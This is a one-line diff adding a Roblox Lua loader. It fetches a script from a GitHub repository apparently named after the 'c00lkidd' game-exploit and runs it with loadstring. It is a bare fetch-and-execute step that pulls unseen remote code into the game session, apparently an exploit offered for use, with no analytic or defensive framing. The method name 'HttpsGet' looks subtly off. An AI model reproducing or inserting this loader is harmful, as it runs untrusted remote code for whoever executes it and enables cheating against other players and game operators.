@@ -1,0 +1,1 @@
+loadstring(game:HttpsGet("https://raw.githubusercontent.com/KenzoSSto1/FE-c00lkidd/refs/heads/main/qwerty2.lua",true))()
